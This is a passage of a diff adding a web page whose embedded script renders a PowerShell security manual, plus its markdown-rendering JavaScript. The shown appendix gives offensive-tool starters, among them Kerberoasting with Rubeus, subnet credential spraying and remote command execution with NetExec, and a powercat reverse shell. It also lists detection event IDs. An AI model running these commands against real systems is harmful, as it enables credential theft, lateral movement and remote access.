Select-Object DisplayName,DisplayVersion,Publisher | Export-Csv \"$out\\software.csv\" -NoTypeInformation\n'HKLM:\\...\\Run','HKCU:\\...\\Run' | ForEach-Object { Get-ItemProperty ($_ -replace '\\.\\.\\.','Software\\Microsoft\\Windows\\CurrentVersion') } | Out-File \"$out\\runkeys.txt\"\nwevtutil epl Security \"$out\\Security.evtx\"          # export the Security log for offline analysis\n\n# Hash everything collected (chain of custody)\nGet-ChildItem $out -File | Get-FileHash -Algorithm SHA256 | Export-Csv \"$out\\HASHES.csv\" -NoTypeInformation\n\"Collected to $out\"\n```\n\n> Also belongs here: your full **Master Recon** one-shot and the complete **IR eradication** runbook — drop them in as you grow the manual.\n\n## Appendix B — Projects by Others, in depth\n\nShort, practical starters for the third-party tools in the Arsenal. **Authorised use only.** Load each per its own docs; expect AV to flag the unmaintained ones.\n\n**PowerView** — AD recon (now inside PowerSploit's `./Recon/`)\n\n```powershell\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | Select-Object samaccountname           # Kerberoastable accounts\nGet-DomainComputer | Select-Object dnshostname, operatingsystem\nFind-LocalAdminAccess                                        # where does my user have local admin?\n```\n\n**PowerUp** — local privilege-escalation checks (PowerSploit's `./Privesc/`)\n\n```powershell\nImport-Module .\\PowerUp.ps1\nInvoke-AllChecks            # unquoted paths, writable services, AlwaysInstallElevated, more\n```\n\n**Rubeus** — Kerberos abuse\n\n```powershell\nRubeus.exe kerberoast /outfile:hashes.txt     # grab crackable service tickets\nRubeus.exe asreproast                         # users with pre-auth disabled\n```\n\n**BloodHound CE + SharpHound** — attack-path mapping\n\n```powershell\n# Collect with the matching SharpHound, then import the ZIP into the BloodHound CE UI\nSharpHound.exe -c All --zipfilename loot.zip\n```\n\n**NetExec** — the Swiss-army knife for lateral movement (run from Linux/WSL)\n\n```bash\nnxc smb 10.0.0.0/24 -u user -p 'Pass' --shares     # spray creds, list shares across a subnet\nnxc smb 10.0.0.5 -u user -p 'Pass' -x 'whoami'      # execute a command\n```\n\n**Powercat** — PowerShell netcat\n\n```powershell\n. .\\powercat.ps1\npowercat -c 10.0.0.5 -p 443 -e cmd                  # reverse shell to a listener\npowercat -l -p 8000 -of C:\\recv.bin                 # listen and receive a file\n```\n\n**Empire**, **Nishang**, **Invoke-Obfuscation** and **AMSITrigger** — full C2, script libraries and evasion research; follow each project's own README, in a lab, with permission.\n\n## Appendix C — Quick Reference\n\n**Security event IDs**\n\n| ID | Meaning | ID | Meaning |\n| --- | --- | --- | --- |\n| 4624 | Logon success | 4688 | Process created |\n| 4625 | Logon failure | 4698 | Scheduled task created |\n| 4648 | Explicit-credential logon | 4720 | User account created |\n| 4672 | Special privileges assigned | 4732 / 4728 | Added to admin group |\n| 4769 | Kerberos ticket (0x17 = roast) | 7045 | Service installed |\n| 4104 | PowerShell script block | 1102 | Audit log cleared ⚠️ |\n\n**Common LOLBins** (living-off-the-land binaries attackers abuse): `powershell.exe` · `cmd.exe` · `rundll32.exe` · `regsvr32.exe` · `mshta.exe` · `wmic.exe` · `certutil.exe` · `bitsadmin.exe` · `msbuild.exe` · `installutil.exe`.\n\n**Security-relevant registry keys**\n\n| Key | Why it matters |\n| --- | --- |\n| `...\\Control\\SecurityProviders\\WDigest` → `UseLogonCredential` | `1` caches plaintext creds in LSASS; harden to `0` |\n| `...\\Control\\Lsa` → `RunAsPPL` | `1` protects LSASS from memory reads |\n| `...\\Windows\\Installer` → `AlwaysInstallElevated` | `1` (both HKLM+HKCU) = instant SYSTEM |\n| `...\\Services\\USBSTOR` → `Start` | `3` USB storage on, `4` off |\n| `...\\CurrentVersion\\Run` (HKLM/HKCU) | Classic autostart persistence |\n\n**Encoding cheats**\n\n```powershell\n# UTF-8 Base64 (data)                vs      UTF-16LE Base64 (what -EncodedCommand wants)\n[Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($s))\n[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($s))\n[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b))      # decode\n```\n\n---\n\n*For educational and authorized security use only. Always obtain written permission before running any technique against systems you do not own.*\n";
+
+/* ---------------- inline markdown ---------------- */
+function esc(s){return s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");}
+function inline(s){
+  const codes=[];
+  s=s.replace(/`([^`]+)`/g,(m,c)=>{codes.push(c);return "\u0000"+(codes.length-1)+"\u0000";});
+  s=esc(s);
+  s=s.replace(/\[([^\]]+)\]\(([^)]+)\)/g,(m,t,u)=>`<a href="${u}" target="_blank" rel="noopener">${t}</a>`);
+  s=s.replace(/\*\*([^*]+)\*\*/g,"<strong>$1</strong>");
+  s=s.replace(/(^|[^*\w])\*([^*]+)\*(?!\w)/g,"$1<em>$2</em>");
+  s=s.replace(/\u0000(\d+)\u0000/g,(m,i)=>`<code>${esc(codes[+i])}</code>`);
+  return s;
+}
+
+/* ---------------- powershell highlighter ---------------- */
+function hlCode(frag){
+  let t=esc(frag);
+  t=t.replace(/\b([A-Z][a-z]+-[A-Za-z][\w]+)\b/g,'<span class="c-cmd">$1</span>');
+  t=t.replace(/(\$[\w:]+)/g,'<span class="c-var">$1</span>');
+  t=t.replace(/(^|\s)(-[A-Za-z][\w]*)/g,'$1<span class="c-par">$2</span>');
+  return t;
+}
+function hl(code){
+  let out="",buf="",i=0;const n=code.length;
+  const flush=()=>{if(buf){out+=hlCode(buf);buf="";}};
+  while(i<n){
+    const ch=code[i];
+    if(ch==="#"){flush();let j=i;while(j<n&&code[j]!=="\n")j++;out+=`<span class="c-com">${esc(code.slice(i,j))}</span>`;i=j;continue;}
+    if(ch==="'"){flush();let j=i+1;while(j<n&&code[j]!=="'")j++;j++;out+=`<span class="c-str">${esc(code.slice(i,Math.min(j,n)))}</span>`;i=Math.min(j,n);continue;}
+    if(ch==='"'){flush();let j=i+1;while(j<n&&code[j]!=='"')j++;j++;out+=`<span class="c-str">${esc(code.slice(i,Math.min(j,n)))}</span>`;i=Math.min(j,n);continue;}
+    buf+=ch;i++;
+  }
+  flush();return out;
+}
+
+/* ---------------- block renderer ---------------- */
+function isTableSep(l){return /^\s*\|?[\s:|-]+\|?\s*$/.test(l)&&l.indexOf("-")>=0;}
+function cells(r){return r.replace(/^\s*\|/,"").replace(/\|\s*$/,"").split("|").map(c=>c.trim());}
+
+function blocks(lines){
+  let html="",i=0;const n=lines.length;
+  while(i<n){
+    let ln=lines[i];
+    if(ln.trim()===""){i++;continue;}
+    // raw html (cover image etc.)
+    if(/^\s*</.test(ln)){html+=ln;i++;continue;}
+    // fenced code
+    let fm=ln.match(/^```(\w*)/);
+    if(fm){i++;let buf=[];while(i<n&&!/^```/.test(lines[i])){buf.push(lines[i]);i++;}i++;
+      html+=`<div class="code"><button class="copy" type="button">copy</button><pre><code>${hl(buf.join("\n"))}</code></pre></div>`;continue;}
+    // table
+    if(/^\s*\|/.test(ln)&&i+1<n&&isTableSep(lines[i+1])){
+      const head=cells(ln);i+=2;const rows=[];
+      while(i<n&&/^\s*\|/.test(lines[i])){rows.push(cells(lines[i]));i++;}
+      html+='<div class="tablewrap"><table><thead><tr>'+head.map(c=>`<th>${inline(c)}</th>`).join("")+"</tr></thead><tbody>"+
+        rows.map(r=>"<tr>"+r.map(c=>`<td>${inline(c)}</td>`).join("")+"</tr>").join("")+"</tbody></table></div>";continue;}
+    // blockquote
+    if(/^>/.test(ln)){let buf=[];while(i<n&&/^>/.test(lines[i])){buf.push(lines[i].replace(/^>\s?/,""));i++;}
+      html+=`<blockquote class="callout">${blocks(buf)}</blockquote>`;continue;}
+    // list
+    if(/^\s*-\s+/.test(ln)){let items=[];
+      while(i<n&&/^\s*-\s+/.test(lines[i])){items.push(lines[i].replace(/^\s*-\s+/,""));i++;}
+      html+="<ul>"+items.map(t=>`<li>${inline(t)}</li>`).join("")+"</ul>";continue;}
+    // headings inside bodies / quotes
+    let hm=ln.match(/^(#{3,6})\s+(.*)$/);
+    if(hm){html+=`<h3>${inline(hm[2])}</h3>`;i++;continue;}
+    let qm=ln.match(/^##\s+(.*)$/);
+    if(qm){html+=`<h4 class="qh">${inline(qm[1])}</h4>`;i++;continue;}
+    // paragraph
+    let buf=[];
+    while(i<n&&lines[i].trim()!==""&&!/^\s*[<>|#-]|^```/.test(lines[i])){buf.push(lines[i]);i++;}
+    if(buf.length)html+=`<p>${inline(buf.join(" "))}</p>`;
+    else{html+=`<p>${inline(ln)}</p>`;i++;}
+  }
+  return html;
+}
+
+/* ---------------- split into parts & sections ---------------- */
+function splitDoc(src){
+  let lines=src.replace(/\r\n/g,"\n").split("\n");
+  // drop the markdown TOC block
+  const a=lines.findIndex(l=>/<!--\s*TOC START/.test(l));
+  const b=lines.findIndex(l=>/<!--\s*TOC END/.test(l));
+  if(a>=0&&b>a)lines.splice(a,b-a+1);
+  const out=[];let fence=false,part=null,sec=null;
+  for(let raw of lines){
+    if(/^```/.test(raw))fence=!fence;
+    if(!fence&&raw.trim()==="---")continue;
+    if(!fence&&/^# /.test(raw)){part={title:raw.slice(2).trim(),pre:[],sections:[]};sec=null;out.push(part);continue;}
+    if(!fence&&/^## /.test(raw)&&out.length>1){sec={title:raw.slice(3).trim(),body:[]};part.sections.push(sec);continue;}
+    if(!part){continue;}
+    (sec?sec.body:part.pre).push(raw);
+  }
+  return out;
+}
+
+/* ---------------- badges & numbering ---------------- */
+const EMOJI=/^([\p{Extended_Pictographic}\u200D\uFE0F]+)\s*(.*)$/u;
+function badgeOf(title){
+  const m=title.match(EMOJI);
+  if(m)return{badge:m[1],text:m[2]};
+  if(/^Chapter 0/i.test(title))return{badge:"📖",text:title};
+  if(/^Appendices/i.test(title))return{badge:"🗂",text:title};
+  return{badge:"§",text:title};
+}
+function numOf(title){
+  const m=title.match(/^(Appendix\s+[A-C]|[A-C]|\d+(?:\.\d+)?)\b[.\s—–-]*(.*)$/);
+  if(m){let num=m[1].replace(/^Appendix\s+/,"");return{num,text:m[2]||title,az:/^[A-C]$/.test(num)};}
+  return{num:"•",text:title,az:true};
+}
+
+const CHEV='<svg class="chev" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M9 6l6 6-6 6"/></svg>';
+const SCHEV='<svg class="schev" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M9 6l6 6-6 6"/></svg>';
+
+/* ---------------- build DOM ---------------- */
+const parts=splitDoc(SRC);
+const hero=parts.shift();
+
+// hero
+(function(){
+  const words=hero.title.split(" ");const last=words.pop();
+  document.getElementById("hero").innerHTML=
+    `<h1 class="title">${esc(words.join(" "))}<br><span class="thin">${esc(last)}</span></h1>`+
+    `<div class="herobody">${blocks(hero.pre)}</div>`;
+})();
+
+const doc=document.getElementById("doc");
+const nav=document.getElementById("nav");
+parts.forEach((p,idx)=>{
+  const {badge,text}=badgeOf(p.title);
+  const pid="p"+idx;
+  const det=document.createElement("details");
+  det.className="part";det.open=true;det.id=pid;
+  let body=blocks(p.pre);
+  p.sections.forEach(s=>{
+    const {num,text:st,az}=numOf(s.title);
+    body+=`<details class="sec" open><summary><span class="ssum">`+
+      `<span class="num${az?" az":""}">${esc(num)}</span>`+
+      `<span class="sname">${inline(st)}</span>${SCHEV}</span></summary>`+
+      `<div class="secbody">${blocks(s.body)}</div></details>`;
+  });
+  det.innerHTML=`<summary><span class="psum">`+
+    `<span class="badge">${badge}</span>`+
+    `<span class="ptitle"><div class="pname">${inline(text)}</div></span>`+
+    (p.sections.length?`<span class="count">${p.sections.length}</span>`:"")+
+    `${CHEV}</span></summary><div class="partbody">${body}</div>`;
+  doc.appendChild(det);
+  const a=document.createElement("a");a.href="#"+pid;
+  a.innerHTML=`<span class="bd">${badge}</span>${esc(text.replace(/\s*—.*/,"").replace(/\s*\(.*/,""))}`;
+  nav.appendChild(a);
+});
+
+/* ---------------- interactions ---------------- */
+const allDetails=sel=>document.querySelectorAll(sel);
+document.getElementById("expand").onclick=()=>allDetails("details").forEach(d=>d.open=true);
+document.getElementById("collapse").onclick=()=>{allDetails("details.sec").forEach(d=>d.open=false);allDetails("details.part").forEach(d=>d.open=false);};
+
+document.addEventListener("click",e=>{
+  const b=e.target.closest(".copy");if(!b)return;
+  const code=b.parentElement.querySelector("code").innerText;
+  navigator.clipboard.writeText(code).then(()=>{b.textContent="copied";setTimeout(()=>b.textContent="copy",1200);});
+});
+
+// search filter
+const q=document.getElementById("q");
+const noresult=document.getElementById("noresult");
+q.addEventListener("input",()=>{
+  const term=q.value.trim().toLowerCase();
+  let anyPart=false;
+  document.querySelectorAll("details.part").forEach(part=>{
+    const ptitle=part.querySelector(".pname").textContent.toLowerCase();
+    let anySec=false;
+    const secs=part.querySelectorAll("details.sec");
+    if(secs.length){
+      secs.forEach(sec=>{
+        const hit=!term||sec.textContent.toLowerCase().includes(term)||ptitle.includes(term);
+        sec.classList.toggle("hidden",!hit);
+        if(hit){anySec=true;if(term)sec.open=true;}
+      });
+    }else{
+      anySec=!term||part.textContent.toLowerCase().includes(term);
+    }
+    const show=anySec||(!term?true:ptitle.includes(term));
+    part.classList.toggle("hidden",!show);
+    if(show){anyPart=true;if(term)part.open=true;}
+    if(!term){part.open=true;part.querySelectorAll("details.sec").forEach(s=>s.open=true);}
+  });
+  noresult.style.display=anyPart?"none":"block";
+});
+
+// back to top
+const totop=document.getElementById("totop");
+addEventListener("scroll",()=>{totop.style.display=scrollY>600?"flex":"none";});
+totop.onclick=()=>scrollTo({top:0,behavior:"smooth"});
+</script>
+<script src="../mark.js?v=26"></script>
+<script src="../share.js?v=1" data-auto></script>
+</body>
+</html>
